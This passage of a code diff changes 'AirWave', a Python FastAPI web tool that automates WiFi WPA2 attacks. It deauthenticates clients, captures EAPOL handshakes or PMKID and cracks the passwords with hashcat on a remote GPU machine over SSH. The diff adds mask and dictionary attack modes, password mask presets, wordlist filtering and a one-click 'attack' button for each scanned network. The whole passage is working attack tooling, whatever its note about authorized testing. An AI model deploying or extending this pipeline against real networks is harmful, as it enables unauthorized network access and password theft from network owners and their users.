-                    capture_output=True, text=True,
-                )
-                eapol_count = len([x for x in r.stdout.strip().split("\n") if x.strip()])
-                log_attack(f"当前 EAPOL 帧数: {eapol_count}")
-                if eapol_count >= 2:
+            waited = 0
+            eapol_count = 0
+            while waited < wait_time:
+                time.sleep(2)
+                waited += 2
+                # airodump 的输出由看门线程逐行过滤，这里只看标志文件是否存在
+                if os.path.exists(flag_file):
                     got_handshake = True
-                    log_attack("抓到握手！停止后续 deauth。")
+                    log_attack(f"抓到握手（airodump 已标记 WPA handshake，第 {waited} 秒），停止后续 deauth。")
                     break
+            if got_handshake:
+                break
+            # 本轮没抓到，再统计一次帧数用于日志/诊断（每轮只跑一次 tshark）
+            total, from_ap, from_sta = eapol_counts(cap_file, bssid)
+            eapol_count = total
+            if not client_mac and from_ap > 0:
+                peer = eapol_peer(cap_file, bssid)
+                if peer:
+                    client_mac = peer
+                    log_attack(f"从 AP 的 M1 帧里发现客户端 MAC: {client_mac}（下一轮改为精准 deauth）")
+            log_attack(f"本轮结束，EAPOL {eapol_count} 帧（AP→STA {from_ap}，STA→AP {from_sta}，尚未形成握手）")
 
         log_attack("停止抓包...")
         try:
@@ -417,19 +989,15 @@ def run_attack(bssid: str, channel: int, essid: str):
                 pass
         time.sleep(2)
 
-        # 最终确认
+        # 最终确认（同样要求双向）
         cap_file = f"{cap_prefix}-01.cap"
-        if not got_handshake and os.path.exists(cap_file):
-            r = subprocess.run(["sudo", "tshark", "-r", cap_file, "-Y", "eapol"],
-                               capture_output=True, text=True)
-            if len([x for x in r.stdout.strip().split("\n") if x.strip()]) >= 2:
-                got_handshake = True
-
         if not got_handshake:
-            with state_lock:
-                attack_state["status"] = "failed"
-                attack_state["result"] = {"error": "未抓到有效 EAPOL 握手。建议：增加 deauth 轮数、确认客户端在线、或换信号更强的位置。"}
-            return
+            total, from_ap, from_sta = eapol_counts(cap_file, bssid)
+            if from_ap >= 1 and from_sta >= 1:
+                got_handshake = True
+            else:
+                # 允许仅 M1 提取 PMKID：继续走转换，转换不出来再判定失败
+                log_attack(f"未形成双向握手（EAPOL {total} 帧，AP→STA {from_ap}，STA→AP {from_sta}），尝试从 M1 提取 PMKID...")
 
         # ---- 阶段3: 转换哈希 ----
         with state_lock:
@@ -442,9 +1010,12 @@ def run_attack(bssid: str, channel: int, essid: str):
                        capture_output=True, text=True, timeout=60)
 
         if not os.path.exists(hash_file) or os.path.getsize(hash_file) == 0:
+            diag = analyze_capture(cap_file, bssid, station_count, station_macs)
+            fail = build_attack_failure(diag)
+            log_attack("哈希转换失败：" + fail["summary"])
             with state_lock:
                 attack_state["status"] = "failed"
-                attack_state["result"] = {"error": "哈希转换失败（文件为空）。可能握手不完整，重试一次。"}
+                attack_state["result"] = fail
             return
 
         hash_size = os.path.getsize(hash_file)
@@ -508,23 +1079,21 @@ def run_attack(bssid: str, channel: int, essid: str):
             attack_state["status"] = "cracking"
 
         # 直接前台运行 hashcat（Windows SSH 非交互式会话中后台进程会立刻退出，必须前台运行）
-        hashcat_cmd = (
-            f"cd '{hashcat_dir}'; "
-            f".\\{hashcat_exe} -a 3 -m {mode} {remote_hash_rel} {mask} -D 2 --potfile-disable"
-        )
-        log_attack("Hashcat 运行中（GPU 加速）...")
         try:
-            r = subprocess.run(
-                ssh_cmd(config) + ["powershell -Command \"" + hashcat_cmd.replace("\"", "\\\"") + "\""],
-                capture_output=True, text=True, timeout=300,
-            )
-            output = r.stdout + r.stderr
-        except subprocess.TimeoutExpired as e:
-            output = (e.stdout or "") + (e.stderr or "")
-            log_attack("Hashcat 运行超时（300秒）")
+            hashcat_cmd = build_hashcat_ps(config, remote_hash_rel, params)
+        except ValueError as ve:
+            with state_lock:
+                attack_state["status"] = "failed"
+                attack_state["result"] = {"error": str(ve)}
+            return
+        mode_txt = {"mask": "掩码暴力", "dict": "字典攻击", "hybrid6": "字典+掩码", "hybrid7": "掩码+字典"}.get(params.get("mode", "mask"), "掩码暴力")
+        log_attack(f"Hashcat 运行中（{mode_txt}，GPU 加速）...")
+        output = run_hashcat_stream(config, hashcat_cmd, timeout=3600)
+        if output.endswith("TIMEOUT"):
+            log_attack("Hashcat 运行超时（3600秒）")
             with state_lock:
                 attack_state["status"] = "error"
-                attack_state["result"] = {"error": "Hashcat 运行超时（300秒），掩码空间可能太大"}
+                attack_state["result"] = {"error": "Hashcat 运行超时（3600秒），可缩小掩码空间或用字典"}
             try:
                 subprocess.run(ssh_cmd(config) + [f'del "{remote_hash}" 2>nul'], capture_output=True, timeout=10)
             except Exception:
@@ -589,7 +1158,22 @@ def run_attack(bssid: str, channel: int, essid: str):
             log_attack("未破解（掩码空间已耗尽或超时）。可尝试更长掩码或字典攻击。")
             with state_lock:
                 attack_state["status"] = "exhausted"
-                attack_state["result"] = {"error": "掩码未命中。建议增加掩码长度、使用字典攻击，或确认密码复杂度。"}
+                attack_state["result"] = {
+                    "error": "掩码未命中。建议增加掩码长度、使用字典攻击，或确认密码复杂度。",
+                    "reasons": [
+                        "握手已成功取得，Hashcat 也跑完了，只是候选空间里没有真实密码。",
+                        "失败点不在抓包，而在掩码/字典覆盖范围：目标密码长度、字符集或特殊字符超出当前设置。",
+                    ],
+                    "missing": [
+                        f"当前模式: {params.get('mode', 'mask')}，掩码: {params.get('mask') or '(未设置)'}，字典: {params.get('wordlist') or '(未选择)'}",
+                        "需要包含真实密码的候选空间（更长掩码、更全字典）",
+                    ],
+                    "advice": [
+                        "先用 weakpass_2_wifi 系列字典跑一遍，再按结果长度做定向掩码。",
+                        "掩码长度每加 1 位，空间扩大 10 倍（?d），注意估算耗时。",
+                        "确认目标密码是否含大小写混合或符号，纯数字掩码打不到。",
+                    ],
+                }
 
     except Exception as e:
         log_attack(f"发生错误: {str(e)}")
@@ -598,8 +1182,9 @@ def run_attack(bssid: str, channel: int, essid: str):
             attack_state["result"] = {"error": str(e)[:300]}
 
 
-def run_attack_from_asset(filename: str):
+def run_attack_from_asset(filename: str, params: Optional[dict] = None):
     """从资产文件直接发起破解（跳过抓包）"""
+    params = params or {}
     global attack_state
     with state_lock:
         attack_state = {"status": "starting", "log": [], "result": None, "target": {"bssid": "", "channel": 0, "essid": ""}}
@@ -678,23 +1263,21 @@ def run_attack_from_asset(filename: str):
         with state_lock:
             attack_state["status"] = "cracking"
 
-        hashcat_cmd = (
-            f"cd '{hashcat_dir}'; "
-            f".\\{hashcat_exe} -a 3 -m {mode} {remote_hash_rel} {mask} -D 2 --potfile-disable"
-        )
-        log_attack("Hashcat 运行中（GPU 加速）...")
         try:
-            r = subprocess.run(
-                ssh_cmd(config) + ["powershell -Command \"" + hashcat_cmd.replace("\"", "\\\"") + "\""],
-                capture_output=True, text=True, timeout=300,
-            )
-            output = r.stdout + r.stderr
-        except subprocess.TimeoutExpired as e:
-            output = (e.stdout or "") + (e.stderr or "")
-            log_attack("Hashcat 运行超时（300秒）")
+            hashcat_cmd = build_hashcat_ps(config, remote_hash_rel, params)
+        except ValueError as ve:
+            with state_lock:
+                attack_state["status"] = "failed"
+                attack_state["result"] = {"error": str(ve)}
+            return
+        mode_txt = {"mask": "掩码暴力", "dict": "字典攻击", "hybrid6": "字典+掩码", "hybrid7": "掩码+字典"}.get(params.get("mode", "mask"), "掩码暴力")
+        log_attack(f"Hashcat 运行中（{mode_txt}，GPU 加速）...")
+        output = run_hashcat_stream(config, hashcat_cmd, timeout=3600)
+        if output.endswith("TIMEOUT"):
+            log_attack("Hashcat 运行超时（3600秒）")
             with state_lock:
                 attack_state["status"] = "error"
-                attack_state["result"] = {"error": "Hashcat 运行超时（300秒），掩码空间可能太大"}
+                attack_state["result"] = {"error": "Hashcat 运行超时（3600秒），可缩小掩码空间或用字典"}
             try:
                 subprocess.run(ssh_cmd(config) + [f'del "{remote_hash}" 2>nul'], capture_output=True, timeout=10)
             except Exception:
@@ -754,7 +1337,22 @@ def run_attack_from_asset(filename: str):
             log_attack("未破解（掩码空间已耗尽或超时）。")
             with state_lock:
                 attack_state["status"] = "exhausted"
-                attack_state["result"] = {"error": "掩码未命中。建议增加掩码长度、使用字典攻击，或确认密码复杂度。"}
+                attack_state["result"] = {
+                    "error": "掩码未命中。建议增加掩码长度、使用字典攻击，或确认密码复杂度。",
+                    "reasons": [
+                        "握手已成功取得，Hashcat 也跑完了，只是候选空间里没有真实密码。",
+                        "失败点不在抓包，而在掩码/字典覆盖范围：目标密码长度、字符集或特殊字符超出当前设置。",
+                    ],
+                    "missing": [
+                        f"当前模式: {params.get('mode', 'mask')}，掩码: {params.get('mask') or '(未设置)'}，字典: {params.get('wordlist') or '(未选择)'}",
+                        "需要包含真实密码的候选空间（更长掩码、更全字典）",
+                    ],
+                    "advice": [
+                        "先用 weakpass_2_wifi 系列字典跑一遍，再按结果长度做定向掩码。",
+                        "掩码长度每加 1 位，空间扩大 10 倍（?d），注意估算耗时。",
+                        "确认目标密码是否含大小写混合或符号，纯数字掩码打不到。",
+                    ],
+                }
 
     except Exception as e:
         log_attack(f"发生错误: {str(e)}")
@@ -770,6 +1368,11 @@ def run_attack_from_asset(filename: str):
 app = FastAPI(title="WiFi Tool")
 
 
+class ScanStartModel(BaseModel):
+    duration: Optional[int] = None
+    continuous: Optional[bool] = None
+
+
 class ConfigModel(BaseModel):
     windows_host: str = ""
     windows_user: str = ""
@@ -778,6 +1381,10 @@ class ConfigModel(BaseModel):
     hashcat_path: str = "C:\\Users\\7950x\\Desktop\\software i like\\wifi_windows_test\\hashcat-6.2.6\\hashcat.exe"
     hashcat_mask: str = "?d?d?d?d?d?d?d?d"
     hashcat_mode: str = "22000"
+    hashcat_workload: int = 2
+    hashcat_device: int = 2
+    hashcat_force: bool = True
+    wordlist_dir: str = ""
     scan_duration: int = 20
     scan_refresh: int = 2
     scan_continuous: bool = True
@@ -790,6 +1397,14 @@ class AttackModel(BaseModel):
     bssid: str
     channel: int
     essid: str
+    mode: str = "mask"
+    mask: str = ""
+    charset: str = ""
+    dictionary: str = ""
+    workload: int = 2
+    device: int = 2
+    force: bool = True
+    hash_mode: str = "22000"
 
 
 @app.get("/", response_class=HTMLResponse)
@@ -905,10 +1520,16 @@ async def test_worker(cfg: ConfigModel):
     all_ok = all(r["ok"] for r in results)
     return {"ok": all_ok, "results": results}
 @app.post("/api/scan/start")
-async def start_scan():
+async def start_scan(req: Optional[ScanStartModel] = None):
     config = load_config()
-    continuous = config.get("scan_continuous", False)
-    dur = 0 if continuous else int(config.get("scan_duration", 20))
+    if req is not None and req.continuous is not None:
+        continuous = req.continuous
+    else:
+        continuous = config.get("scan_continuous", False)
+    if req is not None and req.duration:
+        dur = 0 if continuous else int(req.duration)
+    else:
+        dur = 0 if continuous else int(config.get("scan_duration", 20))
     t = threading.Thread(target=run_scan, args=(dur, continuous), daemon=True)
     t.start()
     return {"ok": True}
@@ -985,20 +1606,62 @@ async def delete_scan(filename: str):
 
 @app.post("/api/attack/start")
 async def start_attack(attack: AttackModel):
-    t = threading.Thread(target=run_attack, args=(attack.bssid, attack.channel, attack.essid), daemon=True)
+    params = attack.dict()
+    t = threading.Thread(target=run_attack, args=(attack.bssid, attack.channel, attack.essid, params), daemon=True)
     t.start()
     return {"ok": True}
 
 
 class AssetAttackModel(BaseModel):
     filename: str
+    mode: str = "mask"
+    mask: str = ""
+    charset: str = ""
+    dictionary: str = ""
+    workload: int = 2
+    device: int = 2
+    force: bool = True
+    hash_mode: str = "22000"
 
 
 @app.post("/api/attack/from_asset")
 async def attack_from_asset(req: AssetAttackModel):
-    t = threading.Thread(target=run_attack_from_asset, args=(req.filename,), daemon=True)
+    params = req.dict()
+    t = threading.Thread(target=run_attack_from_asset, args=(req.filename, params), daemon=True)
     t.start()
     return {"ok": True}
+
+
+# ---- 字典 ----
+@app.get("/api/wordlists")
+async def get_wordlists():
+    cfg = load_config()
+    if not cfg.get("windows_host") or not cfg.get("windows_user"):
+        return {"ok": False, "error": "未配置 Windows 计算节点", "files": []}
+    try:
+        files = list_wordlists(cfg)
+        return {"ok": True, "dir": _wordlist_dir(cfg), "files": files}
+    except Exception as e:
+        return {"ok": False, "error": str(e)[:200], "files": []}
+
+
+class WordlistFilterModel(BaseModel):
+    name: str
+    length: int = 8
+    charset: str = "lower_digit"
+
+
+@app.post("/api/wordlists/filter")
+async def filter_wordlist_api(req: WordlistFilterModel):
+    cfg = load_config()
+    if not cfg.get("windows_host") or not cfg.get("windows_user"):
+        return {"ok": False, "error": "未配置 Windows 计算节点"}
+    try:
+        return filter_wordlist(cfg, req.name, req.length, req.charset)
+    except subprocess.TimeoutExpired:
+        return {"ok": False, "error": "过滤超时（字典可能过大）"}
+    except Exception as e:
+        return {"ok": False, "error": str(e)[:200]}
 
 
 @app.get("/api/attack/status")
@@ -1067,7 +1730,7 @@ HTML_PAGE = r"""
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>WiFi 测试工具</title>
+<title>AirWave v0.2.3</title>
 <style>
 :root {
   --bg: #0d1117;
@@ -1085,7 +1748,7 @@ HTML_PAGE = r"""
 }
 * { margin:0; padding:0; box-sizing:border-box; }
 body {
-  font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', 'PingFang SC', 'Microsoft YaHei', sans-serif;
+  font-family: 'Cascadia Code', -apple-system, BlinkMacSystemFont, 'Segoe UI', 'PingFang SC', 'Microsoft YaHei', sans-serif;
   background: var(--bg);
   color: var(--text);
   min-height: 100vh;
@@ -1420,13 +2083,14 @@ button, .tab, .btn, .btn-sm { touch-action: manipulation; -webkit-user-select: n
 <body>
 
 <div class="header">
-  <h1><span class="dot"></span> WiFi 测试工具</h1>
+  <h1><span class="dot"></span> AirWave <span style="font-size:12px; font-weight:400; color:var(--text2); font-family:monospace;">v0.2.3</span></h1>
   <div class="tabs">
     <button class="tab active" onclick="switchTab('scan')">扫描</button>
     <button class="tab" onclick="switchTab('assets')">资产</button>
     <button class="tab" onclick="switchTab('attack')">攻击</button>
     <button class="tab" onclick="switchTab('known')">已知 WiFi</button>
     <button class="tab" onclick="switchTab('config')">配置</button>
+    <button class="tab" onclick="switchTab('about')">About</button>
   </div>
 </div>
 
@@ -1496,6 +2160,113 @@ button, .tab, .btn, .btn-sm { touch-action: manipulation; -webkit-user-select: n
         <button id="attack-btn" class="btn btn-primary" onclick="startAttack()" disabled>开始攻击</button>
       </div>
     </div>
+
+    <div class="card">
+      <div class="card-title">破解参数</div>
+      <div class="form-grid">
+        <div class="form-group">
+          <label>攻击模式</label>
+          <select id="attack-mode" onchange="onAttackModeChange()">
+            <option value="mask">掩码暴力 (-a 3)</option>
+            <option value="dict">字典攻击 (-a 0)</option>
+            <option value="hybrid6">字典 + 掩码 (-a 6)</option>
+            <option value="hybrid7">掩码 + 字典 (-a 7)</option>
+          </select>
+        </div>
+        <div class="form-group">
+          <label>哈希模式 (-m)</label>
+          <input id="attack-hashmode" value="22000">
+        </div>
+      </div>
+
+      <div id="mask-group">
+        <div class="form-grid" style="margin-top:16px;">
+          <div class="form-group">
+            <label>掩码预设</label>
+            <select id="attack-mask-preset" onchange="applyAttackMaskPreset()">
+              <option value="">自定义</option>
+              <option value="?d?d?d?d?d?d?d?d">8位纯数字</option>
+              <option value="?l?l?l?l?l?l?l?l">8位小写字母</option>
+              <option value="?l?l?l?l?l?l?l?d">8位小写+数字</option>
+              <option value="?u?l?l?l?l?l?l?d">8位首大写+小写+数字</option>
+              <option value="?h?h?h?h?h?h?h?h">8位十六进制</option>
+              <option value="?d?d?d?d?d?d?d?d?d?d?d">手机号 11 位</option>
+            </select>
+          </div>
+          <div class="form-group">
+            <label>掩码</label>
+            <input id="attack-mask" value="?d?d?d?d?d?d?d?d">
+          </div>
+          <div class="form-group full">
+            <label>自定义字符集 (-1，可留空)</label>
+            <input id="attack-charset" placeholder="例如 ?l?d?s">
+          </div>
+        </div>
+      </div>
+
+      <div id="dict-group" style="display:none; margin-top:16px;">
+        <div class="form-grid">
+          <div class="form-group">
+            <label>字典文件（位于 Windows wordlists 目录）</label>
+            <div style="display:flex; gap:8px;">
+              <select id="attack-dict" style="flex:1;"></select>
+              <button class="btn btn-ghost btn-sm" onclick="loadWordlists()">刷新</button>
+            </div>
+          </div>
+          <div class="form-group">
+            <label>按长度预切分（可选，跑得更快）</label>
+            <div style="display:flex; gap:8px; align-items:center;">
+              <input id="dict-len" type="number" value="8" style="width:72px;">
+              <select id="dict-charset" style="flex:1;">
+                <option value="digit">纯数字</option>
+                <option value="lower">纯小写</option>
+                <option value="lower_digit">小写+数字</option>
+                <option value="upper_lower_digit">大小写+数字</option>
+                <option value="lower_upper_digit_symbol">含符号</option>
+                <option value="any">不限字符</option>
+              </select>
+            </div>
+          </div>
+        </div>
+        <div style="margin-top:12px; display:flex; gap:12px; align-items:center; flex-wrap:wrap;">
+          <button class="btn btn-ghost btn-sm" onclick="filterWordlist()">预切分并应用</button>
+          <span id="dict-filter-info" style="font-size:12px; color:var(--text2);"></span>
+        </div>
+      </div>
+
+      <div class="form-grid" style="margin-top:16px;">
+        <div class="form-group">
+          <label>负载类型 (-w)</label>
+          <select id="attack-workload">
+            <option value="1">1 低（桌面不卡）</option>
+            <option value="2" selected>2 经济</option>
+            <option value="3">3 默认</option>
+            <option value="4">4 极限（GPU 满载）</option>
+          </select>
+        </div>
+        <div class="form-group">
+          <label>设备类型 (-D)</label>
+          <select id="attack-device">
+            <option value="1">1 CPU</option>
+            <option value="2" selected>2 GPU (CUDA)</option>
+            <option value="3">3 GPU (OpenCL)</option>
+            <option value="0">0 自动</option>
+          </select>
+        </div>
+        <div class="form-group">
+          <label>其他</label>
+          <label style="display:flex;align-items:center;gap:8px;cursor:pointer;padding-top:6px;">
+            <input type="checkbox" id="attack-force" checked style="width:auto;">
+            <span style="font-size:12px;color:var(--text2);">--force（忽略告警，SSH 非交互会话必需）</span>
+          </label>
+        </div>
+      </div>
+      <div id="attack-progress" style="display:none; margin-top:16px;">
+        <div class="progress-bar"><div class="fill" id="attack-progress-fill" style="width:0%"></div></div>
+        <div id="attack-progress-text" style="font-size:12px;color:var(--text2);margin-top:6px;font-family:'Cascadia Code',monospace;"></div>
+      </div>
+    </div>
+
     <div class="card">
       <div class="card-title">实时日志</div>
       <div id="attack-log" class="log-box">等待攻击开始...</div>
@@ -1578,8 +2349,49 @@ button, .tab, .btn, .btn-sm { touch-action: manipulation; -webkit-user-select: n
           <input id="cfg-mode" value="22000">
         </div>
         <div class="form-group">
+          <label>掩码预设</label>
+          <select id="cfg-mask-preset" onchange="applyMaskPreset()">
+            <option value="">自定义</option>
+            <option value="?d?d?d?d?d?d?d?d">8位纯数字</option>
+            <option value="?l?l?l?l?l?l?l?l">8位小写字母</option>
+            <option value="?l?l?l?l?l?l?l?d">8位小写+数字</option>
+            <option value="?u?l?l?l?l?l?l?d">8位首大写+小写+数字</option>
+            <option value="?h?h?h?h?h?h?h?h">8位十六进制</option>
+            <option value="1?d?d?d?d?d?d?d?d?d?d">手机号 11 位</option>
+          </select>
+        </div>
+        <div class="form-group">
           <label>掩码</label>
           <input id="cfg-mask" value="?d?d?d?d?d?d?d?d">
+        </div>
+        <div class="form-group">
+          <label>负载类型 (-w)</label>
+          <select id="cfg-workload">
+            <option value="1">1 低</option>
+            <option value="2">2 经济</option>
+            <option value="3">3 默认</option>
+            <option value="4">4 极限</option>
+          </select>
+        </div>
+        <div class="form-group">
+          <label>设备类型 (-D)</label>
+          <select id="cfg-device">
+            <option value="1">1 CPU</option>
+            <option value="2">2 GPU (CUDA)</option>
+            <option value="3">3 GPU (OpenCL)</option>
+            <option value="0">0 自动</option>
+          </select>
+        </div>
+        <div class="form-group">
+          <label>字典目录（留空则用 hashcat 同级 wordlists）</label>
+          <input id="cfg-wordlist" placeholder="C:\...\hashcat-6.2.6\wordlists">
+        </div>
+        <div class="form-group">
+          <label>--force</label>
+          <label style="display:flex;align-items:center;gap:8px;cursor:pointer;padding-top:6px;">
+            <input type="checkbox" id="cfg-force" style="width:auto;">
+            <span style="font-size:12px;color:var(--text2);">SSH 非交互会话下忽略告警</span>
+          </label>
         </div>
       </div>
       <div style="margin-top:16px; display:flex; gap:12px; align-items:center; flex-wrap:wrap;">
@@ -1594,9 +2406,27 @@ button, .tab, .btn, .btn-sm { touch-action: manipulation; -webkit-user-select: n
     </div>
   </div>
 
+  <!-- 关于面板 -->
+  <div id="panel-about" class="panel">
+    <div class="card">
+      <div class="card-title"><span>关于 AirWave</span></div>
+      <div style="font-size:14px; line-height:2.2;">
+        <div>版本：<span style="color:var(--accent); font-family:monospace;">v0.2.3</span></div>
+        <div>邮箱：<a href="mailto:806414615@qq.com" style="color:var(--accent); text-decoration:none;">806414615@qq.com</a></div>
+        <div>网站：<a href="https://github.com/proapgandistic/AirWave" target="_blank" style="color:var(--accent); text-decoration:none;">https://github.com/proapgandistic/AirWave</a></div>
+        <div>相关项目：<a href="https://github.com/proapgandistic/PiSubGhz" target="_blank" style="color:var(--accent); text-decoration:none;">PiSubGhz</a>（树莓派 Sub-GHz 工具）</div>
+      </div>
+      <div style="margin-top:18px; padding-top:14px; border-top:1px solid var(--border); color:var(--text2); font-size:12px; line-height:1.9;">
+        WiFi WPA2 安全测试自动化工具<br>
+        Kali 树莓派抓包 + Windows GPU 破解<br>
+        仅供学习与授权测试使用
+      </div>
+    </div>
+  </div>
+
 </div>
 
-<div class="footer">WiFi 测试工具 · 仅供学习与授权测试使用</div>
+<div class="footer">AirWave v0.2.3 · 仅供学习与授权测试使用</div>
 
 <script>
 let currentTarget = null;
@@ -1789,6 +2619,7 @@ function renderAPs(aps) {
     + '<th>BSSID</th>'
     + '<th style="cursor:pointer" onclick="setSort(\'channel\')">频道 ' + sortArrow('channel') + '</th>'
     + '<th>加密</th>'
+    + '<th>WPS</th>'
     + '<th style="cursor:pointer" onclick="setSort(\'client_count\')">用户 ' + sortArrow('client_count') + '</th>'
     + '<th>操作</th></tr></thead><tbody>';
   const sorted = [...aps].sort((a, b) => {
@@ -1801,8 +2632,19 @@ function renderAPs(aps) {
     const enc = ap.privacy || '';
     let badge = '<span class="badge badge-blue">' + enc + '</span>';
     if (enc.includes('WPA3')) badge = '<span class="badge badge-purple">WPA3</span>';
+    else if (enc.includes('WPA2') && enc.includes('WPA')) badge = '<span class="badge badge-green">WPA2</span>';
     else if (enc.includes('WPA2')) badge = '<span class="badge badge-green">WPA2</span>';
-    else if (enc === 'OPN' || enc === '') badge = '<span class="badge badge-red">开放</span>';
+    else if (enc.includes('WPA')) badge = '<span class="badge badge-yellow">WPA1</span>';
+    else if (enc.includes('WEP')) badge = '<span class="badge badge-red">WEP</span>';
+    else if (enc === 'OPN' || enc === '' || enc === 'OPEN') badge = '<span class="badge" style="background:var(--bg3);color:var(--text2)">开放</span>';
+    let wpsBadge = '<span class="badge" style="background:var(--bg3);color:var(--text2)">未知</span>';
+    if (ap.wps === true) {
+      const wv = ap.wps_version ? ' v' + ap.wps_version : '';
+      const wl = ap.wps_locked ? ' (锁)' : '';
+      wpsBadge = '<span class="badge badge-purple" title="' + escapeHtml(ap.wps_device || '') + '">WPS' + wv + wl + '</span>';
+    } else if (ap.wps === false) {
+      wpsBadge = '<span class="badge" style="background:var(--bg3);color:var(--text2)">无</span>';
+    }
     const cc = ap.client_count || 0;
     const userBadge = cc > 0
       ? '<span class="badge badge-green" style="cursor:pointer" title="点击查看客户端">' + cc + '</span>'
@@ -1815,11 +2657,12 @@ function renderAPs(aps) {
       + '<td style="font-family:monospace;font-size:12px;color:var(--text2)">' + ap.bssid + '</td>'
       + '<td>' + ap.channel + '</td>'
       + '<td>' + badge + '</td>'
+      + '<td>' + wpsBadge + '</td>'
       + '<td>' + userBadge + '</td>'
       + '<td onclick="event.stopPropagation()"><button class="btn btn-sm btn-primary" onclick="selectTarget(\'' + ap.bssid + '\',' + ap.channel + ',\'' + escapeHtml(ap.essid).replace(/'/g, "\\'") + '\')">攻击</button></td>'
       + '</tr>';
     // 展开详情行
-    html += '<tr id="' + detailId + '" style="display:none"><td colspan="7" style="padding:0;border:none;background:var(--bg2)">';
+    html += '<tr id="' + detailId + '" style="display:none"><td colspan="8" style="padding:0;border:none;background:var(--bg2)">';
     if (cc > 0 && ap.clients) {
       html += '<div style="padding:12px 16px;border-left:3px solid var(--accent)">';
       html += '<div style="font-size:12px;color:var(--text2);margin-bottom:8px;font-weight:500">关联客户端 (' + cc + ')</div>';
@@ -1873,6 +2716,80 @@ function selectTarget(bssid, channel, essid) {
 }
 
 // ---- 攻击 ----
+function onAttackModeChange() {
+  const mode = document.getElementById('attack-mode').value;
+  const dictMode = mode === 'dict' || mode === 'hybrid6' || mode === 'hybrid7';
+  document.getElementById('dict-group').style.display = dictMode ? '' : 'none';
+  document.getElementById('mask-group').style.display = (mode === 'dict') ? 'none' : '';
+  if (dictMode && !document.getElementById('attack-dict').options.length) loadWordlists();
+}
+
+function applyAttackMaskPreset() {
+  const sel = document.getElementById('attack-mask-preset');
+  if (sel.value) document.getElementById('attack-mask').value = sel.value;
+}
+
+function collectAttackParams() {
+  const mode = document.getElementById('attack-mode').value;
+  return {
+    mode: mode,
+    mask: document.getElementById('attack-mask').value,
+    charset: document.getElementById('attack-charset').value,
+    dictionary: document.getElementById('attack-dict').value || '',
+    workload: parseInt(document.getElementById('attack-workload').value) || 2,
+    device: parseInt(document.getElementById('attack-device').value) || 2,
+    force: document.getElementById('attack-force').checked,
+    hash_mode: document.getElementById('attack-hashmode').value || '22000'
+  };
+}
+
+async function loadWordlists() {
+  const sel = document.getElementById('attack-dict');
+  const cur = sel.value;
+  sel.innerHTML = '<option value="">加载中...</option>';
+  try {
+    const r = await fetch('/api/wordlists');
+    const data = await r.json();
+    if (!data.ok) {
+      sel.innerHTML = '<option value="">' + escapeHtml(data.error || '无法读取字典目录') + '</option>';
+      return;
+    }
+    if (!data.files.length) {
+      sel.innerHTML = '<option value="">wordlists 目录为空</option>';
+      return;
+    }
+    sel.innerHTML = data.files.map(f =>
+      `<option value="${escapeHtml(f.name)}">${escapeHtml(f.name)}（${(f.size/1048576).toFixed(1)} MB）</option>`).join('');
+    if (cur) sel.value = cur;
+  } catch (e) {
+    sel.innerHTML = '<option value="">加载失败</option>';
+  }
+}
+
+async function filterWordlist() {
+  const name = document.getElementById('attack-dict').value;
+  const info = document.getElementById('dict-filter-info');
+  if (!name) { info.textContent = '先选择字典文件'; return; }
+  const len = parseInt(document.getElementById('dict-len').value) || 8;
+  const cs = document.getElementById('dict-charset').value;
+  info.textContent = '预切分中...（大字典需要几十秒）';
+  try {
+    const r = await fetch('/api/wordlists/filter', {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({name: name, length: len, charset: cs})
+    });
+    const data = await r.json();
+    if (!data.ok) { info.textContent = '失败：' + (data.error || ''); return; }
+    info.textContent = '已生成 ' + (data.count != null ? data.count + ' 条' : '过滤副本') + '，已自动切换';
+    await loadWordlists();
+    const base = data.path.split('/').pop();
+    document.getElementById('attack-dict').value = base;
+  } catch (e) {
+    info.textContent = '失败：' + e;
+  }
+}
+
 async function startAttack() {
   if (!currentTarget) return;
   const btn = document.getElementById('attack-btn');
@@ -1880,11 +2797,13 @@ async function startAttack() {
   btn.innerHTML = '<span class="spinner"></span> 攻击中...';
   document.getElementById('attack-result').innerHTML = '';
   document.getElementById('attack-log').innerHTML = '';
+  document.getElementById('attack-progress').style.display = 'none';
+  document.getElementById('attack-progress-fill').style.width = '0%';
 
   await fetch('/api/attack/start', {
     method: 'POST',
     headers: {'Content-Type': 'application/json'},
-    body: JSON.stringify(currentTarget)
+    body: JSON.stringify(Object.assign({}, currentTarget, collectAttackParams()))
   });
 
   if (attackPoller) clearInterval(attackPoller);
@@ -1928,6 +2847,21 @@ async function pollAttack() {
     logBox.scrollTop = logBox.scrollHeight;
   }
 
+  // 实时进度（Hashcat）
+  const prog = data.progress;
+  if (data.status === 'cracking') {
+    document.getElementById('attack-progress').style.display = '';
+    if (prog) {
+      document.getElementById('attack-progress-fill').style.width = (prog.percent || 0) + '%';
+      document.getElementById('attack-progress-text').textContent =
+        '进度 ' + (prog.percent || 0).toFixed(2) + '%（' + prog.done + '/' + prog.total + '）'
+        + (data.speed ? ' · ' + data.speed : '')
+        + (data.recovered ? ' · ' + data.recovered : '');
+    }
+  } else if (['success', 'failed', 'exhausted', 'error'].includes(data.status)) {
+    document.getElementById('attack-progress').style.display = 'none';
+  }
+
   // 结束状态
   if (['success', 'failed', 'exhausted', 'error'].includes(data.status)) {
     clearInterval(attackPoller);
@@ -1943,11 +2877,37 @@ async function pollAttack() {
           <div class="password">${escapeHtml(data.result.password)}</div>
           <div class="meta">已保存到「已知 WiFi」列表</div>
         </div>`;
-    } else if (data.result && data.result.error) {
+    } else if (data.result && (data.result.error || data.result.reasons)) {
+      const r = data.result;
+      const d = r.diagnosis || null;
+      const reasons = (r.reasons && r.reasons.length) ? r.reasons : [r.error];
+      const missing = r.missing || [];
+      const advice = r.advice || [];
+      const rows = d ? [
+        ['抓包帧数', d.packets],
+        ['EAPOL 总帧', d.eapol_total],
+        ['AP→客户端 (M1/M3)', d.eapol_from_ap],
+        ['客户端→AP (M2/M4)', d.eapol_from_sta],
+        ['关联客户端', d.station_count],
+        ['PMKID', d.pmkid],
+        ['可用 hc22000 哈希', d.hash_total],
+      ] : [];
+      const li = (x) => `<div style="color:var(--text2);font-size:13px;line-height:1.7">· ${escapeHtml(String(x))}</div>`;
       document.getElementById('attack-result').innerHTML = `
         <div class="card" style="border-color:var(--red)">
           <div style="color:var(--red);font-weight:500;margin-bottom:8px">失败原因</div>
-          <div style="color:var(--text2);font-size:13px">${escapeHtml(data.result.error)}</div>
+          ${reasons.map(li).join('')}
